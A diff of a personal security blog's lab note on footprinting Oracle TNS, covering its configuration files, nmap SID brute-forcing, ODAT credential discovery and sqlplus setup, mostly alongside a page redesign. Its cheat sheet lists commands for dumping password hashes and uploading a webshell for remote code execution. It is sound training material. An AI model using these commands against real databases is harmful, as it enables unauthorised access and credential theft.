@@ -25,6 +25,8 @@
   <meta name="author" content="Aymane Elouafi">
   <meta name="robots" content="index, follow, max-image-preview:large">
   <meta name="google-site-verification" content="P6WC3YGSehH9r2o-Lon_-tKZGpFiOWJjHD41vtJqLsk">
+  <meta name="theme-color" content="#faf9f6">
+  <meta name="color-scheme" content="light">
   <link rel="canonical" href="https://aymaneelouafi.me/oracle-tns.html">
   <link rel="icon" href="/favicon.ico" sizes="48x48">
   <link rel="icon" href="/favicon.svg" type="image/svg+xml">
@@ -104,165 +106,170 @@
 
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/style.css?v=f8c0f41403">
-  <script defer src="/menu.js?v=f8c0f41403"></script>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;1,400&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/style.css?v=62364b4f85">
+  <script defer src="/menu.js?v=62364b4f85"></script>
 </head>
-<body>
-  <div class="aurora" aria-hidden="true"><span class="b1"></span><span class="b2"></span><span class="b3"></span></div>
-  <div class="topbar">
-    <button class="menu-toggle" aria-label="Open menu" aria-expanded="false">☰ menu</button>
-    <a class="topbar-home" href="/">~/aymane</a>
-  </div>
-  <div class="backdrop" id="backdrop"></div>
-  <aside class="sidebar" id="sidebar">
-    <div class="sidebar-inner">
-      <p class="sidebar-title">// methodology &amp; notes</p>
-    <details class="nav-phase nav-live" open>
-      <summary><span class="nav-num"><i class="live-dot" aria-hidden="true"></i></span><span class="nav-label">Live projects</span><span class="nav-count">3</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="enterprise-network.html">Enterprise Network Lab</a></li>
-          <li><a href="recon-agent.html">AI Pentest Agent</a></li>
-          <li><a href="api-attack-detection.html">Web API Attack Detection with AI</a></li>
-        </ul>
-      </div>
-    </details>
-    <details class="nav-phase" open>
-      <summary><span class="nav-num">1</span><span class="nav-label">Information Gathering</span><span class="nav-count">13</span></summary>
-        <div class="nav-section">
-          <span class="nav-sec-title">Host Discovery &amp; Port Scanning</span>
-          <ul>
-            <li><a href="nmap.html">Network Enumeration with Nmap</a></li>
-          </ul>
-        </div>
-        <div class="nav-section">
-          <span class="nav-sec-title">Service Enumeration / Footprinting</span>
-          <ul>
-            <li><a href="nfs.html">Footprinting NFS</a></li>
-            <li><a href="ftp.html">Footprinting FTP</a></li>
-            <li><a href="dns.html">Footprinting DNS</a></li>
-            <li><a href="smtp.html">Footprinting SMTP</a></li>
-            <li><a href="imap-pop3.html">Footprinting IMAP / POP3</a></li>
-            <li><a href="snmp.html">Footprinting SNMP</a></li>
-            <li><a href="mysql.html">Footprinting MySQL</a></li>
-            <li><a href="mssql.html">Footprinting MSSQL</a></li>
-            <li><a href="oracle-tns.html" class="current">Footprinting Oracle TNS</a></li>
-            <li><a href="ipmi.html">Footprinting IPMI</a></li>
-            <li><a href="windows-remote-management.html">Footprinting Windows Remote Management (RDP, WinRM, WMI)</a></li>
-            <li><a href="linux-remote-management.html">Footprinting Linux Remote Management (SSH, Rsync, R-Services)</a></li>
-          </ul>
-        </div>
-        <div class="nav-section empty"><span class="nav-sec-title">Web Recon<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">2</span><span class="nav-label">Vulnerability Assessment</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Known Vulnerabilities (version → CVE)<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Web Vulnerabilities<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Misconfigurations &amp; Default Credentials<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase" open>
-      <summary><span class="nav-num">3</span><span class="nav-label">Exploitation</span><span class="nav-count">1</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Service / Network Exploitation<em>soon</em></span></div>
-        <div class="nav-section">
-          <span class="nav-sec-title">Web Exploitation</span>
-          <ul>
-            <li><a href="wordpress.html">Hacking WordPress</a></li>
-          </ul>
-        </div>
-        <div class="nav-section empty"><span class="nav-sec-title">Password Attacks<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">4</span><span class="nav-label">Post-Exploitation</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Local Enumeration<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Privilege Escalation (Linux / Windows)<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Looting &amp; Credential Hunting<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">5</span><span class="nav-label">Lateral Movement</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">Pivoting &amp; Tunneling<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Credential Reuse &amp; Pass-the-Hash<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase">
-      <summary><span class="nav-num">6</span><span class="nav-label">Active Directory</span></summary>
-        <div class="nav-section empty"><span class="nav-sec-title">AD Enumeration<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">AD Attacks<em>soon</em></span></div>
-        <div class="nav-section empty"><span class="nav-sec-title">Domain Dominance &amp; Lateral Movement<em>soon</em></span></div>
-    </details>
-    <details class="nav-phase nav-projects">
-      <summary><span class="nav-num">▣</span><span class="nav-label">Projects</span><span class="nav-count">4</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="enterprise-lab-part1.html">Enterprise Lab, Part 1 — pfSense, VLANs, a DMZ and a Suricata IDS</a></li>
-          <li><a href="cloud-soc-aws.html">Cloud-Native SOC on AWS — Purple Teaming &amp; Detection Engineering</a></li>
-          <li><a href="proxmox-ceph-vxlan.html">Hyper-Converged Proxmox Cluster — Ceph, VXLAN &amp; Grafana</a></li>
-          <li><a href="proxmox-ha-cluster.html">High-Availability Proxmox VE Cluster with Shared NAS</a></li>
-        </ul>
-      </div>
-    </details>
-    <details class="nav-phase nav-walk">
-      <summary><span class="nav-num">★</span><span class="nav-label">HTB Walkthroughs</span><span class="nav-count">1</span></summary>
-      <div class="nav-section">
-        <ul>
-          <li><a href="cap.html">Cap - HTB Walkthrough</a></li>
-        </ul>
-      </div>
-    </details>
+<body class="page-doc">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="site-header-inner">
+      <button class="menu-toggle" type="button" aria-controls="sidebar" aria-expanded="false" aria-label="Open the notes menu"><svg viewBox="0 0 20 20" width="20" height="20" aria-hidden="true"><path d="M3 5.5h14M3 10h14M3 14.5h14" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg></button>
+      <a class="brand" href="/"><svg class="brand-mark" viewBox="0 0 100 100" aria-hidden="true"><rect width="100" height="100" rx="22"/><path d="M29 79 L50 21 L71 79 M37.5 60 L62.5 60"/></svg><span>Aymane Elouafi</span></a>
+      <nav class="site-nav" aria-label="Main">
+        <a href="/#projects">Projects</a>
+        <a href="/#notes">Notes</a>
+        <a class="ext" href="https://github.com/aymane-elouafi" target="_blank" rel="noopener">GitHub</a>
+        <a class="ext" href="https://www.linkedin.com/in/aymane-elouafi" target="_blank" rel="noopener">LinkedIn</a>
+      </nav>
     </div>
+  </header>
+  <div class="doc-shell">
+  <aside class="sidebar" id="sidebar" aria-label="Notes">
+    <div class="sidebar-head">
+      <span>Notes</span>
+      <button class="sidebar-close" type="button" aria-label="Close the notes menu"><svg viewBox="0 0 20 20" width="20" height="20" aria-hidden="true"><path d="M5 5l10 10M15 5L5 15" fill="none" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg></button>
+    </div>
+    <nav class="sidebar-inner" aria-label="All notes">
+      <details class="nav-group nav-live" open>
+        <summary><span class="nav-num"><span class="live-dot" aria-hidden="true"></span></span><span class="nav-label">Live projects</span><span class="nav-count">3</span></summary>
+        <ul>
+          <li><a href="/enterprise-network.html">Enterprise Network Lab</a></li>
+          <li><a href="/recon-agent.html">AI Pentest Agent</a></li>
+          <li><a href="/api-attack-detection.html">Web API Attack Detection with AI</a></li>
+        </ul>
+      </details>
+      <p class="nav-title">Methodology</p>
+      <details class="nav-group" open>
+        <summary><span class="nav-num">01</span><span class="nav-label">Information Gathering</span><span class="nav-count">13</span></summary>
+        <p class="nav-sec">Host Discovery &amp; Port Scanning</p>
+        <ul>
+          <li><a href="/nmap.html">Network Enumeration with Nmap</a></li>
+        </ul>
+        <p class="nav-sec">Service Enumeration / Footprinting</p>
+        <ul>
+          <li><a href="/nfs.html">NFS</a></li>
+          <li><a href="/ftp.html">FTP</a></li>
+          <li><a href="/dns.html">DNS</a></li>
+          <li><a href="/smtp.html">SMTP</a></li>
+          <li><a href="/imap-pop3.html">IMAP / POP3</a></li>
+          <li><a href="/snmp.html">SNMP</a></li>
+          <li><a href="/mysql.html">MySQL</a></li>
+          <li><a href="/mssql.html">MSSQL</a></li>
+          <li><a href="/oracle-tns.html" aria-current="page">Oracle TNS</a></li>
+          <li><a href="/ipmi.html">IPMI</a></li>
+          <li><a href="/windows-remote-management.html">Windows Remote Management (RDP, WinRM, WMI)</a></li>
+          <li><a href="/linux-remote-management.html">Linux Remote Management (SSH, Rsync, R-Services)</a></li>
+        </ul>
+      </details>
+      <div class="nav-group nav-empty"><span class="nav-num">02</span><span class="nav-label">Vulnerability Assessment</span><span class="nav-soon">soon</span></div>
+      <details class="nav-group" open>
+        <summary><span class="nav-num">03</span><span class="nav-label">Exploitation</span><span class="nav-count">1</span></summary>
+        <p class="nav-sec">Web Exploitation</p>
+        <ul>
+          <li><a href="/wordpress.html">Hacking WordPress</a></li>
+        </ul>
+      </details>
+      <div class="nav-group nav-empty"><span class="nav-num">04</span><span class="nav-label">Post-Exploitation</span><span class="nav-soon">soon</span></div>
+      <div class="nav-group nav-empty"><span class="nav-num">05</span><span class="nav-label">Lateral Movement</span><span class="nav-soon">soon</span></div>
+      <div class="nav-group nav-empty"><span class="nav-num">06</span><span class="nav-label">Active Directory</span><span class="nav-soon">soon</span></div>
+      <p class="nav-title">More</p>
+      <details class="nav-group">
+        <summary><span class="nav-num"></span><span class="nav-label">Project write-ups</span><span class="nav-count">4</span></summary>
+        <ul>
+          <li><a href="/enterprise-lab-part1.html">Enterprise Lab, Part 1 — pfSense, VLANs, a DMZ and a Suricata IDS</a></li>
+          <li><a href="/cloud-soc-aws.html">Cloud-Native SOC on AWS — Purple Teaming &amp; Detection Engineering</a></li>
+          <li><a href="/proxmox-ceph-vxlan.html">Hyper-Converged Proxmox Cluster — Ceph, VXLAN &amp; Grafana</a></li>
+          <li><a href="/proxmox-ha-cluster.html">High-Availability Proxmox VE Cluster with Shared NAS</a></li>
+        </ul>
+      </details>
+      <details class="nav-group">
+        <summary><span class="nav-num"></span><span class="nav-label">Walkthroughs</span><span class="nav-count">1</span></summary>
+        <ul>
+          <li><a href="/cap.html">Cap - HTB Walkthrough</a></li>
+        </ul>
+      </details>
+    </nav>
   </aside>
-  <main class="container post">
-
-    <a class="back" href="/">← cd ..</a>
-
-    <span class="series-label">Footprinting Services</span>
-    <h1>Footprinting Oracle TNS</h1>
-    <p class="post-meta">2026-10-24 · #htb #footprinting #oracle #tns #database #odat #sqlplus #enumeration</p>
-
-    <input id="post-search" class="search post-search" type="text"
-           placeholder="search in this post...  (Enter = next, Shift+Enter = previous, Esc = clear)"
-           autocomplete="off">
-    <p id="post-search-count" class="search-count" hidden></p>
-
-  <details class="cheatsheet">
-    <summary><span class="arrow">&#9656;</span> Cheat sheet &mdash; useful commands</summary>
-    <div class="cheat-body">
-      <div class="cheat-row">
-        <code>nmap -p1521 -sV &lt;target&gt; --open</code>
-        <span>Find the Oracle TNS listener</span>
-      </div>
-      <div class="cheat-row">
-        <code>nmap -p1521 --script oracle-sid-brute &lt;target&gt;</code>
-        <span>Brute force the SID</span>
-      </div>
-      <div class="cheat-row">
-        <code>./odat.py all -s &lt;target&gt;</code>
-        <span>Run every ODAT module (creds, misconfigs...)</span>
-      </div>
-      <div class="cheat-row">
-        <code>sqlplus &lt;user&gt;/&lt;pass&gt;@&lt;target&gt;/&lt;SID&gt;</code>
-        <span>Log in to the database</span>
-      </div>
-      <div class="cheat-row">
-        <code>sqlplus &lt;user&gt;/&lt;pass&gt;@&lt;target&gt;/&lt;SID&gt; as sysdba</code>
-        <span>Try logging in as sysdba</span>
-      </div>
-      <div class="cheat-row">
-        <code>select name, password from sys.user$;</code>
-        <span>Dump password hashes</span>
-      </div>
-      <div class="cheat-row">
-        <code>./odat.py utlfile -s &lt;target&gt; -d &lt;SID&gt; -U &lt;u&gt; -P &lt;p&gt; --sysdba --putFile ...</code>
-        <span>Upload a file (webshell to RCE)</span>
-      </div>
-    </div>
-  </details>
-
-
-
-    <article id="content">
+  <div class="backdrop" id="backdrop" hidden></div>
+    <main id="main" class="doc">
+      <header class="doc-head">
+        <nav class="crumbs" aria-label="Breadcrumb"><a href="/">Home</a><span aria-hidden="true">/</span><a href="/#notes">Notes</a><span aria-hidden="true">/</span><span>Footprinting Services</span></nav>
+        <h1>Footprinting Oracle TNS</h1>
+        <p class="doc-dek">Oracle TNS and its config files, scanning port 1521, brute-forcing SIDs, enumerating with ODAT, logging in with sqlplus, dumping hashes and file upload to RCE.</p>
+        <p class="doc-meta"><time datetime="2026-10-24">24 Oct 2026</time><span>11 min read</span><span>Part 9 of 12 in Footprinting Services</span></p>
+      </header>
+      <aside class="doc-rail" aria-label="On this page">
+        <details class="toc" open>
+          <summary>On this page</summary>
+          <div class="toc-search">
+            <svg viewBox="0 0 20 20" width="16" height="16" aria-hidden="true"><circle cx="8.5" cy="8.5" r="5.5" fill="none" stroke="currentColor" stroke-width="1.6"/><path d="M13 13l4 4" stroke="currentColor" stroke-width="1.6" stroke-linecap="round"/></svg>
+            <input id="post-search" type="search" placeholder="Find in this note" aria-label="Find in this note" autocomplete="off">
+            <p id="post-search-count" class="search-count" aria-live="polite" hidden></p>
+          </div>
+          <ol class="toc-list">
+            <li class="toc-l2"><a href="#default-configuration">Default Configuration</a></li>
+            <li class="toc-l3"><a href="#tnsnames-ora">Tnsnames.ora</a></li>
+            <li class="toc-l3"><a href="#listener-ora">Listener.ora</a></li>
+            <li class="toc-l2"><a href="#enumeration-footprinting">Enumeration &amp; Footprinting</a></li>
+            <li class="toc-l3"><a href="#setting-up-odat">Setting up - ODAT</a></li>
+            <li class="toc-l3"><a href="#nmap">Nmap</a></li>
+            <li class="toc-l3"><a href="#nmap-sid-bruteforcing">Nmap - SID Bruteforcing</a></li>
+            <li class="toc-l3"><a href="#odat">ODAT</a></li>
+            <li class="toc-l3"><a href="#setting-up-sqlplus">Setting up - SQLplus</a></li>
+            <li class="toc-l3"><a href="#sqlplus-log-in">SQLplus - Log In</a></li>
+            <li class="toc-l3"><a href="#oracle-rdbms-interaction">Oracle RDBMS - Interaction</a></li>
+            <li class="toc-l3"><a href="#oracle-rdbms-database-enumeration">Oracle RDBMS - Database Enumeration</a></li>
+            <li class="toc-l3"><a href="#oracle-rdbms-extract-password-hashes">Oracle RDBMS - Extract Password Hashes</a></li>
+            <li class="toc-l3"><a href="#oracle-rdbms-file-upload">Oracle RDBMS - File Upload</a></li>
+          </ol>
+        </details>
+      </aside>
+      <div class="doc-body">
+      <details class="cheatsheet" open>
+        <summary><h2>Quick reference</h2><span class="cheat-count">7 commands</span></summary>
+        <div class="cheat-body">
+          <div class="cheat-row">
+            <code>nmap -p1521 -sV &lt;target&gt; --open</code>
+            <span class="cheat-desc">Find the Oracle TNS listener</span>
+            <button class="copy-btn" type="button" data-copy="nmap -p1521 -sV &lt;target&gt; --open" aria-label="Copy: nmap -p1521 -sV &lt;target&gt; --open">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>nmap -p1521 --script oracle-sid-brute &lt;target&gt;</code>
+            <span class="cheat-desc">Brute force the SID</span>
+            <button class="copy-btn" type="button" data-copy="nmap -p1521 --script oracle-sid-brute &lt;target&gt;" aria-label="Copy: nmap -p1521 --script oracle-sid-brute &lt;target&gt;">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>./odat.py all -s &lt;target&gt;</code>
+            <span class="cheat-desc">Run every ODAT module (creds, misconfigs...)</span>
+            <button class="copy-btn" type="button" data-copy="./odat.py all -s &lt;target&gt;" aria-label="Copy: ./odat.py all -s &lt;target&gt;">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>sqlplus &lt;user&gt;/&lt;pass&gt;@&lt;target&gt;/&lt;SID&gt;</code>
+            <span class="cheat-desc">Log in to the database</span>
+            <button class="copy-btn" type="button" data-copy="sqlplus &lt;user&gt;/&lt;pass&gt;@&lt;target&gt;/&lt;SID&gt;" aria-label="Copy: sqlplus &lt;user&gt;/&lt;pass&gt;@&lt;target&gt;/&lt;SID&gt;">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>sqlplus &lt;user&gt;/&lt;pass&gt;@&lt;target&gt;/&lt;SID&gt; as sysdba</code>
+            <span class="cheat-desc">Try logging in as sysdba</span>
+            <button class="copy-btn" type="button" data-copy="sqlplus &lt;user&gt;/&lt;pass&gt;@&lt;target&gt;/&lt;SID&gt; as sysdba" aria-label="Copy: sqlplus &lt;user&gt;/&lt;pass&gt;@&lt;target&gt;/&lt;SID&gt; as sysdba">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>select name, password from sys.user$;</code>
+            <span class="cheat-desc">Dump password hashes</span>
+            <button class="copy-btn" type="button" data-copy="select name, password from sys.user$;" aria-label="Copy: select name, password from sys.user$;">Copy</button>
+          </div>
+          <div class="cheat-row">
+            <code>./odat.py utlfile -s &lt;target&gt; -d &lt;SID&gt; -U &lt;u&gt; -P &lt;p&gt; --sysdba --putFile ...</code>
+            <span class="cheat-desc">Upload a file (webshell to RCE)</span>
+            <button class="copy-btn" type="button" data-copy="./odat.py utlfile -s &lt;target&gt; -d &lt;SID&gt; -U &lt;u&gt; -P &lt;p&gt; --sysdba --putFile ..." aria-label="Copy: ./odat.py utlfile -s &lt;target&gt; -d &lt;SID&gt; -U &lt;u&gt; -P &lt;p&gt; --sysdba --putFile ...">Copy</button>
+          </div>
+        </div>
+      </details>
+        <article id="content" class="prose">
 <p>The <code>Oracle Transparent Network Substrate</code> (<code>TNS</code>) server is a communication protocol that facilitates communication between Oracle databases and applications over networks. Initially introduced as part of the <a href="https://docs.oracle.com/en/database/oracle/oracle-database/18/netag/introducing-oracle-net-services.html">Oracle Net Services</a> software suite, TNS supports various networking protocols between Oracle databases and client applications, such as <code>IPX/SPX</code> and <code>TCP/IP</code> protocol stacks. As a result, it has become a preferred solution for managing large, complex databases in the healthcare, finance, and retail industries. In addition, its built-in encryption mechanism ensures the security of data transmitted, making it an ideal solution for enterprise environments where data security is paramount.</p>
 <p>Over time, TNS has been updated to support newer technologies, including <code>IPv6</code> and <code>SSL/TLS</code> encryption which makes it more suitable for the following purposes:</p>
-<table>
+<div class="table-wrap"><table>
 <thead>
 <tr>
 <th></th>
@@ -277,9 +284,9 @@
 <td>Load balancing</td>
 <td>Security</td>
 </tr>
-</tbody></table>
+</tbody></table></div>
 <p>Furthermore, it enables encryption between client and server communication through an additional layer of security over the TCP/IP protocol layer. This feature helps secure the database architecture from unauthorized access or attacks that attempt to compromise the data on the network traffic. Besides, it provides advanced tools and capabilities for database administrators and developers since it offers comprehensive performance monitoring and analysis tools, error reporting and logging capabilities, workload management, and fault tolerance through database services.</p>
-<h2>Default Configuration</h2>
+<h2 id="default-configuration">Default Configuration<a class="anchor" href="#default-configuration" aria-label="Link to this section">#</a></h2>
 <ul>
 <li>Default config varies depending on the Oracle <strong>version and edition</strong> installed, but some settings are common by default.</li>
 <li>Listener listens for incoming connections on <strong>TCP/1521</strong> by default — can be changed during install or later in the config file.</li>
@@ -304,8 +311,8 @@
 <li>Many organizations still use the <strong>finger service</strong> together with Oracle, which can put Oracle&#39;s service at risk and make it vulnerable when you have the required knowledge of a <strong>home directory</strong>.</li>
 </ul>
 <p>Each database or service has a unique entry in the <a href="https://docs.oracle.com/cd/E11882_01/network.112/e10835/tnsnames.htm">tnsnames.ora</a> file, containing the necessary information for clients to connect to the service. The entry consists of a name for the service, the network location of the service, and the database or service name that clients should use when connecting to the service. For example, a simple <code>tnsnames.ora</code> file might look like this:</p>
-<h3>Tnsnames.ora</h3>
-<pre><code>ORCL =
+<h3 id="tnsnames-ora">Tnsnames.ora<a class="anchor" href="#tnsnames-ora" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Output</span><button class="copy-btn" type="button">Copy</button></div><pre><code>ORCL =
   (DESCRIPTION =
     (ADDRESS_LIST =
       (ADDRESS = (PROTOCOL = TCP)(HOST = 10.129.11.102)(PORT = 1521))
@@ -315,11 +322,11 @@
       (SERVICE_NAME = orcl)
     )
   )
-</code></pre>
+</code></pre></div>
 <p>Here we can see a service called <code>ORCL</code>, which is listening on port <code>TCP/1521</code> on the IP address <code>10.129.11.102</code>. Clients should use the service name <code>orcl</code> when connecting to the service. However, the tnsnames.ora file can contain many such entries for different databases and services. The entries can also include additional information, such as authentication details, connection pooling settings, and load balancing configurations.</p>
 <p>On the other hand, the <code>listener.ora</code> file is a server-side configuration file that defines the listener process&#39;s properties and parameters, which is responsible for receiving incoming client requests and forwarding them to the appropriate Oracle database instance.</p>
-<h3>Listener.ora</h3>
-<pre><code>SID_LIST_LISTENER =
+<h3 id="listener-ora">Listener.ora<a class="anchor" href="#listener-ora" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Output</span><button class="copy-btn" type="button">Copy</button></div><pre><code>SID_LIST_LISTENER =
   (SID_LIST =
     (SID_DESC =
       (SID_NAME = PDB1)
@@ -343,10 +350,10 @@ LISTENER =
   )
 
 ADR_BASE_LISTENER = C:\oracle
-</code></pre>
+</code></pre></div>
 <p>In short, the client-side Oracle Net Services software uses the <code>tnsnames.ora</code> file to resolve service names to network addresses, while the listener process uses the <code>listener.ora</code> file to determine the services it should listen to and the behavior of the listener.</p>
 <p>Oracle databases can be protected by using a so-called PL/SQL Exclusion List (<code>PlsqlExclusionList</code>). It is a user-created text file that needs to be placed in the <code>$ORACLE_HOME/sqldeveloper</code> directory, and it contains the names of PL/SQL packages or types that should be excluded from execution. It serves as a blacklist that cannot be accessed through the Oracle Application Server.</p>
-<table>
+<div class="table-wrap"><table>
 <thead>
 <tr>
 <th><strong>Setting</strong></th>
@@ -421,11 +428,11 @@ ADR_BASE_LISTENER = C:\oracle
 <td><code>LOG_FILE</code></td>
 <td>The file where the log information is stored.</td>
 </tr>
-</tbody></table>
-<h2>Enumeration &amp; Footprinting</h2>
+</tbody></table></div>
+<h2 id="enumeration-footprinting">Enumeration &amp; Footprinting<a class="anchor" href="#enumeration-footprinting" aria-label="Link to this section">#</a></h2>
 <p>Before we can enumerate the TNS listener and interact with it, we need to download a few packages and tools for our <code>Pwnbox</code> instance in case it does not have these already. Here is a list of commands that does all of that:</p>
-<h3>Setting up - ODAT</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sudo apt-get update
+<h3 id="setting-up-odat">Setting up - ODAT<a class="anchor" href="#setting-up-odat" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sudo apt-get update</span>
 sudo apt-get install -y build-essential python3-dev libaio1
 cd ~
 wget https://files.pythonhosted.org/packages/source/c/cx_Oracle/cx_Oracle-8.3.0.tar.gz
@@ -446,11 +453,11 @@ pip3 install pycryptodome
 pip3 install openpyxl
 
 &lt;SNIP&gt;
-</code></pre>
+</code></pre></div>
 <p>Oracle Database Attacking Tool (<code>ODAT</code>) is an open-source penetration testing tool written in Python and designed to enumerate and exploit vulnerabilities in Oracle databases. It can be used to identify and exploit various security flaws, including SQL injection, remote code execution, and privilege escalation.</p>
 <p>Let&#39;s now use <code>nmap</code> to scan the default Oracle TNS listener port.</p>
-<h3>Nmap</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sudo nmap -p1521 -sV 10.129.204.235 --open
+<h3 id="nmap">Nmap<a class="anchor" href="#nmap" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sudo nmap -p1521 -sV 10.129.204.235 --open</span>
 
 Starting Nmap 7.93 ( https://nmap.org ) at 2023-03-06 10:59 EST
 Nmap scan report for 10.129.204.235
@@ -461,11 +468,11 @@ PORT     STATE SERVICE    VERSION
 
 Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
 Nmap done: 1 IP address (1 host up) scanned in 6.64 seconds
-</code></pre>
+</code></pre></div>
 <p>We can see that the port is open, and the service is running. In Oracle RDBMS, a System Identifier (<code>SID</code>) is a unique name that identifies a particular database instance. It can have multiple instances, each with its own System ID. When a client connects to an Oracle database, it specifies the database&#39;s <code>SID</code> along with its connection string. If the client specifies an incorrect SID, the connection attempt will fail. If the client does not specify a SID, the default value defined in the <code>tnsnames.ora</code> file is used.</p>
 <p>There are various ways to enumerate, or better said, guess SIDs. We can use tools like <code>nmap</code>, <code>hydra</code>, <code>odat</code>, and others. Let us use <code>nmap</code> first.</p>
-<h3>Nmap - SID Bruteforcing</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sudo nmap -p1521 -sV 10.129.204.235 --open --script oracle-sid-brute
+<h3 id="nmap-sid-bruteforcing">Nmap - SID Bruteforcing<a class="anchor" href="#nmap-sid-bruteforcing" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sudo nmap -p1521 -sV 10.129.204.235 --open --script oracle-sid-brute</span>
 
 Starting Nmap 7.93 ( https://nmap.org ) at 2023-03-06 11:01 EST
 Nmap scan report for 10.129.204.235
@@ -478,10 +485,10 @@ PORT     STATE SERVICE    VERSION
 
 Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
 Nmap done: 1 IP address (1 host up) scanned in 55.40 seconds
-</code></pre>
+</code></pre></div>
 <p>We can use the <code>odat.py</code> tool to perform a variety of scans to enumerate and gather information about the Oracle database services and its components. Those scans can retrieve database names, versions, running processes, user accounts, vulnerabilities, misconfigurations, etc. Let us use the <code>all</code> option and try all modules of the <code>odat.py</code> tool.</p>
-<h3>ODAT</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ ./odat.py all -s 10.129.204.235
+<h3 id="odat">ODAT<a class="anchor" href="#odat" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> ./odat.py all -s 10.129.204.235</span>
 
 [+] Checking if target 10.129.204.235:1521 is well configured for a connection...
 [+] According to a test, the TNS listener 10.129.204.235:1521 is well configured. Continue...
@@ -494,26 +501,26 @@ Nmap done: 1 IP address (1 host up) scanned in 55.40 seconds
 [+] Valid credentials found: scott/tiger. Continue...
 
 &lt;SNIP&gt;
-</code></pre>
+</code></pre></div>
 <p>In this example, we found valid credentials for the user <code>scott</code> and his password <code>tiger</code>. After that, we can use the tool <code>sqlplus</code> to connect to the Oracle database and interact with it.</p>
 <p>Before we can use <code>sqlplus</code> on our <code>Pwnbox</code>, we need to update and upgrade <code>parrot-core</code> and install the <code>oracle-instantclient-sqlplus</code> package.</p>
-<h3>Setting up - SQLplus</h3>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sudo apt update
+<h3 id="setting-up-sqlplus">Setting up - SQLplus<a class="anchor" href="#setting-up-sqlplus" aria-label="Link to this section">#</a></h3>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sudo apt update</span>
 sudo apt upgrade parrot-core
 sudo apt update
 sudo apt install oracle-instantclient-sqlplus
-</code></pre>
+</code></pre></div>
 <p>If you come across the following error <code>sqlplus: error while loading shared libraries: libsqlplus.so: cannot open shared object file: No such file or directory</code>, please execute the below.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sudo sh -c &quot;echo /usr/lib/oracle/12.2/client64/lib &gt; /etc/ld.so.conf.d/oracle-instantclient.conf&quot;;sudo ldconfig
-</code></pre>
+<div class="codeblock"><div class="code-head"><span>Terminal</span><button class="copy-btn" type="button">Copy</button></div><pre class="has-prompt"><code class="language-shell"><span class="tok-prompt">aymane0x90@htb[/htb]$</span><span class="tok-cmd"> sudo sh -c &quot;echo /usr/lib/oracle/12.2/client64/lib &gt; /etc/ld.so.conf.d/oracle-instantclient.conf&quot;;sudo ldconfig</span>
+</code></pre></div>
 <p>Finally, we can execute <code>sqlplus -v</code> to check if the tool will be executed without errors.</p>
-<pre><code class="language-shell">aymane0x90@htb[/htb]$ sqlplus -v
